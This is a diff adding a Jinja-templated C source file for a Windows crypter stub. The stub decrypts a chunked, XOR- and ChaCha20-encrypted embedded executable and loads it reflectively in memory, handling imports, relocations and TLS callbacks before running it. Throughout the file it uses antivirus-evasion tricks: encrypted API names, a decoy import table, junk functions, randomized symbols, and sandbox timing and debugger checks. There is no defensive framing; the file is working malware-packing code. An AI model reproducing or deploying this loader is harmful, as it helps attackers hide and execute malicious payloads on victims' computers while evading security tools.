@@ -1,0 +1,569 @@
+#pragma GCC optimize("Os")
+
+#include <windows.h>
+#include <winternl.h>
+#include <shlobj.h>
+#include <winreg.h>
+
+#pragma comment(lib, "user32")
+#pragma comment(lib, "shell32")
+#pragma comment(lib, "advapi32")
+
+__attribute__((used))
+static volatile FARPROC _iat_decoy[] = {
+{% for fn in iat_k32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+{% for fn in iat_user32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+{% for fn in iat_shell32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+{% for fn in iat_advapi32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+};
+
+#ifdef __cplusplus
+extern "C" {
+#endif
+
+__attribute__((used, noinline))
+void *memcpy(void *dst, const void *src, size_t n) {
+    volatile unsigned char *d = (volatile unsigned char*)dst;
+    const volatile unsigned char *s = (const volatile unsigned char*)src;
+    while (n--) *d++ = *s++;
+    return dst;
+}
+
+__attribute__((used, noinline))
+void *memset(void *dst, int val, size_t n) {
+    volatile unsigned char *d = (volatile unsigned char*)dst;
+    while (n--) *d++ = (unsigned char)val;
+    return dst;
+}
+
+#ifdef __cplusplus
+}
+#endif
+
+{% for jfn in junk_functions[:junk_functions|length // 2] %}
+{{ jfn }}
+{% endfor %}
+
+static unsigned char {{ sym.fn_xor_decode }}_k[] = {{ str_xor_key }};
+
+static void {{ sym.fn_xor_decode }}(unsigned char *out, const unsigned char *enc, int len) {
+    for (int i = 0; i < len; i++)
+        out[i] = enc[i] ^ {{ sym.fn_xor_decode }}_k[i % {{ str_xor_key_len }}];
+}
+
+{% for jfn in junk_functions[junk_functions|length // 2:] %}
+{{ jfn }}
+{% endfor %}
+
+#define _CC20_ROL(x,n) (((x)<<(n))|((x)>>(32-(n))))
+#define _CC20_QR(a,b,c,d) \
+    (a)+=(b); (d)^=(a); (d)=_CC20_ROL((d),16); \
+    (c)+=(d); (b)^=(c); (b)=_CC20_ROL((b),12); \
+    (a)+=(b); (d)^=(a); (d)=_CC20_ROL((d), 8); \
+    (c)+=(d); (b)^=(c); (b)=_CC20_ROL((b), 7)
+
+static volatile unsigned int {{ sym.var_sigma_x }}[4] = { {{ sigma_xored[0] }}, {{ sigma_xored[1] }}, {{ sigma_xored[2] }}, {{ sigma_xored[3] }} };
+static volatile unsigned int {{ sym.var_sigma_k }}[4] = { {{ sigma_key[0] }},   {{ sigma_key[1] }},   {{ sigma_key[2] }},   {{ sigma_key[3] }} };
+
+static void {{ sym.fn_chacha }}_blk(unsigned int *s, unsigned char out[64]) {
+    unsigned int x[16];
+    int _i;
+    for (_i = 0; _i < 16; _i++) x[_i] = s[_i];
+    for (_i = 0; _i < 10; _i++) {
+        _CC20_QR(x[0],x[4],x[ 8],x[12]); _CC20_QR(x[1],x[5],x[ 9],x[13]);
+        _CC20_QR(x[2],x[6],x[10],x[14]); _CC20_QR(x[3],x[7],x[11],x[15]);
+        _CC20_QR(x[0],x[5],x[10],x[15]); _CC20_QR(x[1],x[6],x[11],x[12]);
+        _CC20_QR(x[2],x[7],x[ 8],x[13]); _CC20_QR(x[3],x[4],x[ 9],x[14]);
+    }
+    for (_i = 0; _i < 16; _i++) {
+        unsigned int v = x[_i] + s[_i];
+        out[_i*4]   = (unsigned char)(v);
+        out[_i*4+1] = (unsigned char)(v >>  8);
+        out[_i*4+2] = (unsigned char)(v >> 16);
+        out[_i*4+3] = (unsigned char)(v >> 24);
+    }
+    s[12]++;
+}
+
+static unsigned char {{ sym.var_chacha_key }}[32]      = {{ chacha_key_xored }};
+static unsigned char {{ sym.var_chacha_key_mask }}[32] = {{ key_mask }};
+static unsigned char {{ sym.var_chacha_nonce }}[12]      = {{ chacha_nonce_xored }};
+static unsigned char {{ sym.var_chacha_nonce_mask }}[12] = {{ nonce_mask }};
+
+static void {{ sym.fn_chacha }}(unsigned char *data, unsigned int len) {
+    unsigned int s[16];
+    int _j;
+    s[0] = {{ sym.var_sigma_x }}[0] ^ {{ sym.var_sigma_k }}[0];
+    s[1] = {{ sym.var_sigma_x }}[1] ^ {{ sym.var_sigma_k }}[1];
+    s[2] = {{ sym.var_sigma_x }}[2] ^ {{ sym.var_sigma_k }}[2];
+    s[3] = {{ sym.var_sigma_x }}[3] ^ {{ sym.var_sigma_k }}[3];
+    for (_j = 0; _j < 8; _j++) {
+        unsigned int bx = _j * 4;
+        s[4+_j] = ((unsigned int)({{ sym.var_chacha_key }}[bx]   ^ {{ sym.var_chacha_key_mask }}[bx]))
+                | ((unsigned int)({{ sym.var_chacha_key }}[bx+1] ^ {{ sym.var_chacha_key_mask }}[bx+1]) <<  8)
+                | ((unsigned int)({{ sym.var_chacha_key }}[bx+2] ^ {{ sym.var_chacha_key_mask }}[bx+2]) << 16)
+                | ((unsigned int)({{ sym.var_chacha_key }}[bx+3] ^ {{ sym.var_chacha_key_mask }}[bx+3]) << 24);
+    }
+    s[12] = 0;
+    for (_j = 0; _j < 3; _j++) {
+        unsigned int bx = _j * 4;
+        s[13+_j] = ((unsigned int)({{ sym.var_chacha_nonce }}[bx]   ^ {{ sym.var_chacha_nonce_mask }}[bx]))
+                 | ((unsigned int)({{ sym.var_chacha_nonce }}[bx+1] ^ {{ sym.var_chacha_nonce_mask }}[bx+1]) <<  8)
+                 | ((unsigned int)({{ sym.var_chacha_nonce }}[bx+2] ^ {{ sym.var_chacha_nonce_mask }}[bx+2]) << 16)
+                 | ((unsigned int)({{ sym.var_chacha_nonce }}[bx+3] ^ {{ sym.var_chacha_nonce_mask }}[bx+3]) << 24);
+    }
+    unsigned char blk[64];
+    unsigned int pos = 0;
+    while (len > 0) {
+        {{ sym.fn_chacha }}_blk(s, blk);
+        unsigned int take = len < 64 ? len : 64;
+        for (unsigned int _k = 0; _k < take; _k++)
+            data[pos+_k] ^= blk[_k];
+        pos += take;
+        len -= take;
+    }
+    memset({{ sym.var_chacha_key }},       0, 32);
+    memset({{ sym.var_chacha_key_mask }},  0, 32);
+    memset({{ sym.var_chacha_nonce }},     0, 12);
+    memset({{ sym.var_chacha_nonce_mask }}, 0, 12);
+}
+
+{% for chunk in payload_chunks %}
+static unsigned char {{ sym.var_chunk_pfx }}{{ loop.index0 }}[] = {{ chunk.data }};
+static unsigned char {{ sym.var_chunk_key_pfx }}{{ loop.index0 }}[] = {{ chunk.key }};
+static unsigned int  {{ sym.var_chunk_len_pfx }}{{ loop.index0 }} = {{ chunk.len }};
+{% endfor %}
+
+typedef LONG  (NTAPI *tNAVM)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef LONG  (NTAPI *tNPVM)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef LONG  (NTAPI *tNFVM)(HANDLE, PVOID*, PSIZE_T, ULONG);
+typedef HMODULE (WINAPI *tLLA)(LPCSTR);
+typedef BOOL  (WINAPI *tFIC)(HANDLE, LPCVOID, SIZE_T);
+typedef void  (WINAPI *tEP)(UINT);
+#ifdef _WIN64
+typedef BOOLEAN (WINAPI *tRAFT)(PRUNTIME_FUNCTION, DWORD, DWORD64);
+#endif
+typedef BOOL  (WINAPI *tDllMain)(HINSTANCE, DWORD, LPVOID);
+
+static tNAVM {{ sym.p_navm }};
+static tNPVM {{ sym.p_npvm }};
+static tNFVM {{ sym.p_nfvm }};
+static tLLA  {{ sym.p_lla }};
+static tFIC  {{ sym.p_fic }};
+static tEP   {{ sym.p_ep }};
+#ifdef _WIN64
+static tRAFT {{ sym.p_raft }};
+#endif
+
+static unsigned char {{ sym.es_ntalloc }}[]   = {{ enc_strings.nt_alloc_vm }};
+static unsigned char {{ sym.es_ntprotect }}[]  = {{ enc_strings.nt_protect_vm }};
+static unsigned char {{ sym.es_ntfree }}[]     = {{ enc_strings.nt_free_vm }};
+static unsigned char {{ sym.es_lla }}[]        = {{ enc_strings.load_lib_a }};
+static unsigned char {{ sym.es_fic }}[]        = {{ enc_strings.flush_icache }};
+static unsigned char {{ sym.es_ep }}[]         = {{ enc_strings.exit_process }};
+#ifdef _WIN64
+static unsigned char {{ sym.es_raft }}[]       = {{ enc_strings.rtl_add_ft }};
+#endif
+static unsigned char {{ sym.es_k32dll }}[]     = {{ enc_strings.kernel32_dll }};
+static unsigned char {{ sym.es_ntdll }}[]      = {{ enc_strings.ntdll_dll }};
+static unsigned char {{ sym.es_inv_scatter }}[256] = {{ enc_strings.inv_scatter }};
+
+static int {{ sym.fn_resolve }}(void) {
+    char _dllbuf[16];
+    {{ sym.fn_xor_decode }}((unsigned char*)_dllbuf, {{ sym.es_k32dll }}, {{ enc_str_lens.kernel32_dll }});
+    HMODULE k32   = GetModuleHandleA(_dllbuf);
+    {{ sym.fn_xor_decode }}((unsigned char*)_dllbuf, {{ sym.es_ntdll }}, {{ enc_str_lens.ntdll_dll }});
+    HMODULE ntdll = GetModuleHandleA(_dllbuf);
+    if (!k32 || !ntdll) return 0;
+
+    char buf[32];
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ntalloc }}, {{ enc_str_lens.nt_alloc_vm }});
+    {{ sym.p_navm }} = (tNAVM)GetProcAddress(ntdll, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ntprotect }}, {{ enc_str_lens.nt_protect_vm }});
+    {{ sym.p_npvm }} = (tNPVM)GetProcAddress(ntdll, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ntfree }}, {{ enc_str_lens.nt_free_vm }});
+    {{ sym.p_nfvm }} = (tNFVM)GetProcAddress(ntdll, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_lla }}, {{ enc_str_lens.load_lib_a }});
+    {{ sym.p_lla }} = (tLLA)GetProcAddress(k32, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_fic }}, {{ enc_str_lens.flush_icache }});
+    {{ sym.p_fic }} = (tFIC)GetProcAddress(k32, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ep }}, {{ enc_str_lens.exit_process }});
+    {{ sym.p_ep }} = (tEP)GetProcAddress(k32, buf);
+
+#ifdef _WIN64
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_raft }}, {{ enc_str_lens.rtl_add_ft }});
+    {{ sym.p_raft }} = (tRAFT)GetProcAddress(ntdll, buf);
+    if (!{{ sym.p_raft }})
+        {{ sym.p_raft }} = (tRAFT)GetProcAddress(k32, buf);
+#endif
+
+    if (!{{ sym.p_navm }} || !{{ sym.p_npvm }} || !{{ sym.p_lla }} || !{{ sym.p_ep }})
+        return 0;
+    return 1;
+}
+
+{% if loader_legit_calls %}
+static void {{ sym.fn_legit_calls }}(void) {
+    /* Read a real registry string so the key handle is actually used */
+    HKEY _hk = NULL;
+    char _pn[128] = {0}; DWORD _pnt = REG_SZ, _pns = (DWORD)sizeof(_pn);
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion",
+            0, KEY_READ, &_hk) == 0) {
+        RegQueryValueExA(_hk, "ProductName", NULL, &_pnt, (LPBYTE)_pn, &_pns);
+        RegCloseKey(_hk);
+    }
+    /* Username */
+    char _nb[64] = {0}; DWORD _nl = (DWORD)sizeof(_nb);
+    GetUserNameA(_nb, &_nl);
+    /* Processor count drives the spin bound */
+    SYSTEM_INFO _si; GetSystemInfo(&_si);
+    DWORD _np = _si.dwNumberOfProcessors ? _si.dwNumberOfProcessors : 1;
+    /* Debugger check — result folded into hash so it can't be dead-stripped */
+    volatile BOOL _dbg = IsDebuggerPresent();
+    /* Performance counter pair */
+    LARGE_INTEGER _qpf, _qpc;
+    QueryPerformanceFrequency(&_qpf);
+    QueryPerformanceCounter(&_qpc);
+    /* Fold everything into a hash the compiler cannot prove is dead */
+    volatile unsigned long _h = (unsigned long)_qpc.LowPart ^ (unsigned long)GetTickCount();
+    DWORD _bound = _np * 512u;
+    for (DWORD _qi = 0; _qi < _bound; _qi++) {
+        unsigned char _pc = (unsigned char)_pn[_qi % (_pns ? _pns : 1)];
+        unsigned char _nc = (unsigned char)_nb[_qi % (_nl ? _nl : 1)];
+        _h ^= ((unsigned long)_pc << 8) | (unsigned long)_nc;
+        _h = (_h << 3) | (_h >> 29);
+    }
+    _h ^= (unsigned long)_dbg ^ (unsigned long)_qpf.LowPart;
+    (void)_h;
+}
+{% endif %}
+
+{% if loader_sleep_obf %}
+static void {{ sym.fn_loader_sleep }}(DWORD ms) {
+    DWORD _t0 = GetTickCount();
+    LARGE_INTEGER _due;
+    _due.QuadPart = -((LONGLONG)ms * 10000LL);
+{% if loader_legit_calls %}
+    HANDLE _wt = CreateWaitableTimerA(NULL, TRUE, NULL);
+    if (_wt) {
+        SetWaitableTimer(_wt, &_due, 0, NULL, NULL, FALSE);
+        for (;;) {
+            {{ sym.fn_legit_calls }}();
+            DWORD _el = GetTickCount() - _t0;
+            if (_el >= ms) break;
+            WaitForSingleObject(_wt, (_el < (ms >> 2)) ? 150 : 80);
+        }
+        CloseHandle(_wt);
+    }
+{% else %}
+    HANDLE _wt = CreateWaitableTimerA(NULL, TRUE, NULL);
+    if (_wt) {
+        SetWaitableTimer(_wt, &_due, 0, NULL, NULL, FALSE);
+        WaitForSingleObject(_wt, ms + 500);
+        CloseHandle(_wt);
+    } else {
+        Sleep(ms);
+    }
+{% endif %}
+    if ((GetTickCount() - _t0) < (ms >> 1))
+        {{ sym.p_ep }}(0);
+}
+{% endif %}
+
+static void {{ sym.fn_scatter_decode }}(unsigned char *out, const unsigned char *enc, unsigned int enc_len, const unsigned char *inv) {
+    unsigned int _n = enc_len >> 1;
+    for (unsigned int _i = 0; _i < _n; _i++)
+        out[_i] = (unsigned char)(inv[enc[_i * 2]] | (inv[enc[_i * 2 + 1]] << 4));
+}
+
+static unsigned char *{{ sym.fn_assemble }}(void) {
+    SIZE_T _ne_sz = (SIZE_T){{ total_ne_len }};
+    PVOID _ne_base = NULL;
+    if ({{ sym.p_navm }}((HANDLE)-1, &_ne_base, 0, &_ne_sz, 0x3000, 0x04) != 0 || !_ne_base)
+        return NULL;
+    unsigned char *ne_buf = (unsigned char*)_ne_base;
+    unsigned int off = 0;
+
+{% for chunk in payload_chunks %}
+    {
+        unsigned int _k = {{ sym.var_chunk_len_pfx }}{{ loop.index0 }};
+        for (unsigned int _j = 0; _j < _k; _j++)
+            {{ sym.var_chunk_pfx }}{{ loop.index0 }}[_j] ^= {{ sym.var_chunk_key_pfx }}{{ loop.index0 }}[_j & 7];
+        memcpy(ne_buf + off, {{ sym.var_chunk_pfx }}{{ loop.index0 }}, _k);
+        off += _k;
+    }
+{% if not loop.last %}
+{% if loader_legit_calls %}    {{ sym.fn_legit_calls }}();
+{% endif %}
+    Sleep({{ loader_chunk_delay_ms }});
+{% endif %}
+{% endfor %}
+
+    unsigned char _inv[256];
+    {{ sym.fn_xor_decode }}(_inv, {{ sym.es_inv_scatter }}, 256);
+
+    SIZE_T _ct_sz = (SIZE_T){{ total_ct_len }};
+    PVOID _ct_base = NULL;
+    if ({{ sym.p_navm }}((HANDLE)-1, &_ct_base, 0, &_ct_sz, 0x3000, 0x04) != 0 || !_ct_base)
+        return NULL;
+    unsigned char *ct_buf = (unsigned char*)_ct_base;
+
+    {{ sym.fn_scatter_decode }}(ct_buf, ne_buf, {{ total_ne_len }}, _inv);
+
+    return ct_buf;
+}
+
+typedef struct { WORD offset : 12; WORD type : 4; } _BRE;
+
+static volatile WORD  {{ sym.var_mz_mask }} = {{ mz_mask }};
+static volatile DWORD {{ sym.var_pe_mask }} = {{ pe_mask }};
+static volatile DWORD {{ sym.var_dpa_mask }} = {{ dpa_mask }};
+
+__attribute__((noinline))
+static int {{ sym.fn_load }}(unsigned char *pd, unsigned int ps) {
+    if (*(WORD*)pd != (WORD)({{ mz_xored }} ^ {{ sym.var_mz_mask }})) return -1;
+
+    unsigned int e_lfanew = *(DWORD*)(pd + 0x3C);
+    unsigned char *nth = pd + e_lfanew;
+
+    if (*(DWORD*)nth != (DWORD)({{ pe_xored }} ^ {{ sym.var_pe_mask }})) return -1;
+
+    WORD num_sec     = *(WORD*)(nth + 0x06);
+    WORD opt_sz      = *(WORD*)(nth + 0x14);
+    DWORD img_sz     = *(DWORD*)(nth + 0x18 + 0x38);
+    DWORD hdr_sz     = *(DWORD*)(nth + 0x18 + 0x3C);
+    ULONG_PTR img_base = *(ULONG_PTR*)(nth + 0x18 + 0x18);
+    DWORD ep_rva     = *(DWORD*)(nth + 0x18 + 0x10);
+    WORD  file_chars = *(WORD*)(nth + 0x16);
+
+    SIZE_T _isz = (SIZE_T)img_sz;
+    PVOID  _bv  = (PVOID)img_base;
+    if ({{ sym.p_navm }}((HANDLE)-1, &_bv, 0, &_isz, 0x3000, 0x04) != 0) {
+        _bv = NULL; _isz = (SIZE_T)img_sz;
+        if ({{ sym.p_navm }}((HANDLE)-1, &_bv, 0, &_isz, 0x3000, 0x04) != 0)
+            return -1;
+    }
+    unsigned char *base = (unsigned char*)_bv;
+
+    memcpy(base, pd, hdr_sz);
+
+    unsigned char *sec_base = nth + 0x18 + opt_sz;
+    unsigned int _si;
+{% if loop_styles.section_copy == "for" %}
+    for (_si = 0; _si < num_sec; _si++) {
+        unsigned char *sh = sec_base + _si * 0x28;
+        DWORD raw_sz  = *(DWORD*)(sh + 0x10);
+        DWORD raw_ptr = *(DWORD*)(sh + 0x14);
+        DWORD virt_rva = *(DWORD*)(sh + 0x0C);
+        if (raw_sz) memcpy(base + virt_rva, pd + raw_ptr, raw_sz);
+    }
+{% else %}
+    _si = 0;
+    while (_si < num_sec) {
+        unsigned char *sh = sec_base + _si * 0x28;
+        DWORD raw_sz  = *(DWORD*)(sh + 0x10);
+        DWORD raw_ptr = *(DWORD*)(sh + 0x14);
+        DWORD virt_rva = *(DWORD*)(sh + 0x0C);
+        if (raw_sz) memcpy(base + virt_rva, pd + raw_ptr, raw_sz);
+        _si++;
+    }
+{% endif %}
+
+    unsigned char *new_nth = base + e_lfanew;
+    ULONG_PTR delta = (ULONG_PTR)base - *(ULONG_PTR*)(new_nth + 0x18 + 0x18);
+
+    if (delta) {
+        DWORD reloc_rva = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x28);
+        DWORD reloc_sz  = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x2C);
+        if (reloc_sz > 0) {
+            IMAGE_BASE_RELOCATION *r = (IMAGE_BASE_RELOCATION*)(base + reloc_rva);
+            unsigned char *end = (unsigned char*)r + reloc_sz;
+            while ((unsigned char*)r < end && r->SizeOfBlock >= sizeof(IMAGE_BASE_RELOCATION) && r->VirtualAddress) {
+                DWORD cnt = (r->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / 2;
+                _BRE *ent = (_BRE*)((unsigned char*)r + sizeof(IMAGE_BASE_RELOCATION));
+{% if loop_styles.reloc == "for" %}
+                for (DWORD _ri = 0; _ri < cnt; _ri++) {
+{% else %}
+                DWORD _ri = 0; while (_ri < cnt) {
+{% endif %}
+                    if (ent[_ri].type == 10) {
+                        ULONG_PTR *p = (ULONG_PTR*)(base + r->VirtualAddress + ent[_ri].offset);
+                        *p += delta;
+                    } else if (ent[_ri].type == 3) {
+                        DWORD *p = (DWORD*)(base + r->VirtualAddress + ent[_ri].offset);
+                        *p += (DWORD)delta;
+                    }
+{% if loop_styles.reloc != "for" %}
+                    _ri++;
+{% endif %}
+                }
+                r = (IMAGE_BASE_RELOCATION*)((unsigned char*)r + r->SizeOfBlock);
+            }
+        }
+    }
+
+    DWORD imp_rva = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x08);
+    DWORD imp_sz  = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x0C);
+    if (imp_sz > 0) {
+        IMAGE_IMPORT_DESCRIPTOR *imp = (IMAGE_IMPORT_DESCRIPTOR*)(base + imp_rva);
+{% if loop_styles.import == "for" %}
+        for (; imp->Name; imp++) {
+{% else %}
+        while (imp->Name) {
+{% endif %}
+            char *dn = (char*)(base + imp->Name);
+            HMODULE hD = {{ sym.p_lla }}(dn);
+{% if loop_styles.import == "for" %}
+            if (!hD) continue;
+{% else %}
+            if (!hD) { imp++; continue; }
+{% endif %}
+            IMAGE_THUNK_DATA *orig = (IMAGE_THUNK_DATA*)(base + (imp->OriginalFirstThunk ? imp->OriginalFirstThunk : imp->FirstThunk));
+            IMAGE_THUNK_DATA *ft   = (IMAGE_THUNK_DATA*)(base + imp->FirstThunk);
+            while (orig->u1.AddressOfData) {
+                FARPROC func = NULL;
+                if (orig->u1.Ordinal >> (sizeof(ULONG_PTR)*8 - 1)) {
+                    func = GetProcAddress(hD, (LPCSTR)(orig->u1.Ordinal & 0xFFFF));
+                } else {
+                    IMAGE_IMPORT_BY_NAME *ibn = (IMAGE_IMPORT_BY_NAME*)(base + orig->u1.AddressOfData);
+                    func = GetProcAddress(hD, (LPCSTR)ibn->Name);
+                }
+                ft->u1.Function = (ULONG_PTR)func;
+                orig++; ft++;
+            }
+{% if loop_styles.import != "for" %}
+            imp++;
+{% endif %}
+        }
+    }
+
+    *(ULONG_PTR*)(new_nth + 0x18 + 0x18) = (ULONG_PTR)base;
+
+    for (_si = 0; _si < num_sec; _si++) {
+        unsigned char *sh = sec_base + _si * 0x28;
+        DWORD ch        = *(DWORD*)(sh + 0x24);
+        DWORD virt_rva  = *(DWORD*)(sh + 0x0C);
+        DWORD virt_sz   = *(DWORD*)(sh + 0x08);
+        DWORD raw_sz    = *(DWORD*)(sh + 0x10);
+        DWORD prot = 0x02;
+        if ((ch & 0x20000000) && (ch & 0x80000000))      prot = 0x40;
+        else if (ch & 0x20000000)                         prot = 0x20;
+        else if (ch & 0x80000000)                         prot = 0x04;
+        PVOID _sp = (PVOID)(base + virt_rva);
+        SIZE_T _ss = (SIZE_T)(virt_sz ? virt_sz : raw_sz);
+        ULONG _op = 0;
+        {{ sym.p_npvm }}((HANDLE)-1, &_sp, &_ss, prot, &_op);
+    }
+
+    { PVOID _hp = (PVOID)base; SIZE_T _hs = (SIZE_T)hdr_sz; ULONG _ho = 0;
+      {{ sym.p_npvm }}((HANDLE)-1, &_hp, &_hs, 0x02, &_ho); }
+
+    if ({{ sym.p_fic }}) {{ sym.p_fic }}((HANDLE)-1, base, (SIZE_T)img_sz);
+
+#ifdef _WIN64
+    {
+        DWORD exc_rva = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x18);
+        DWORD exc_sz  = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x1C);
+        if (exc_sz > 0 && {{ sym.p_raft }}) {
+            PRUNTIME_FUNCTION rf = (PRUNTIME_FUNCTION)(base + exc_rva);
+            {{ sym.p_raft }}(rf, exc_sz / sizeof(RUNTIME_FUNCTION), (DWORD64)base);
+        }
+    }
+#endif
+
+    {
+        DWORD tls_rva = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x48);
+        DWORD tls_sz  = *(DWORD*)(new_nth + 0x18 + {{ dd_base }} + 0x4C);
+        if (tls_sz > 0) {
+            unsigned char *tls = base + tls_rva;
+            ULONG_PTR cb_va = *(ULONG_PTR*)(tls + 0x18);
+            if (cb_va) {
+                PIMAGE_TLS_CALLBACK *cb = (PIMAGE_TLS_CALLBACK*)cb_va;
+                DWORD _dpa = (DWORD)({{ dpa_xored }} ^ {{ sym.var_dpa_mask }});
+                while (*cb) { (*cb)((PVOID)base, _dpa, NULL); cb++; }
+            }
+        }
+    }
+
+    LPVOID entry = base + ep_rva;
+    if (file_chars & 0x2000) {
+        tDllMain dm = (tDllMain)entry;
+        DWORD _dpa = (DWORD)({{ dpa_xored }} ^ {{ sym.var_dpa_mask }});
+        dm((HINSTANCE)base, _dpa, NULL);
+    } else {
+        ((void(*)())entry)();
+    }
+    return 0;
+}
+
+{% if crypter_sleep_check %}
+static int {{ sym.fn_sleep_check }}(void) {
+    LARGE_INTEGER freq, t1, t2;
+    if (!QueryPerformanceFrequency(&freq)) return 1;
+
+    QueryPerformanceCounter(&t1);
+    volatile unsigned long long sink = {{ compute_pattern.init }};
+    for (volatile unsigned int i = 0; i < {{ compute_pattern.iters }}; i++) {
+        {{ compute_pattern.body }}
+    }
+    if (sink == 0) return 0;
+    QueryPerformanceCounter(&t2);
+
+    long long compute_ms = ((t2.QuadPart - t1.QuadPart) * 1000) / freq.QuadPart;
+    if (compute_ms < 5) return 0;
+
+    HANDLE hEvt = CreateEventA(NULL, TRUE, FALSE, NULL);
+    if (hEvt) {
+        QueryPerformanceCounter(&t1);
+        WaitForSingleObject(hEvt, 2000);
+        QueryPerformanceCounter(&t2);
+        CloseHandle(hEvt);
+        long long wait_ms = ((t2.QuadPart - t1.QuadPart) * 1000) / freq.QuadPart;
+        if (wait_ms < 1000) return 0;
+    }
+    return 1;
+}
+{% endif %}
+
+__attribute__((force_align_arg_pointer))
+void _entry(void) {
+    if (!{{ sym.fn_resolve }}()) goto die;
+
+{% if crypter_sleep_check %}
+    if (!{{ sym.fn_sleep_check }}()) { {{ sym.p_ep }}(0); __builtin_unreachable(); }
+{% endif %}
+
+{% if loader_sleep_obf %}
+    {{ sym.fn_loader_sleep }}({{ loader_sleep_ms }});
+{% endif %}
+
+    {
+        unsigned char *buf = {{ sym.fn_assemble }}();
+        if (!buf) { {{ sym.p_ep }}(0); __builtin_unreachable(); }
+
+        {{ sym.fn_chacha }}(buf, {{ total_ct_len }});
+
+        {{ sym.fn_load }}(buf, {{ total_ct_len }});
+
+        {{ sym.p_ep }}(0);
+        __builtin_unreachable();
+    }
+
+die:
+    for (;;) {}
+}
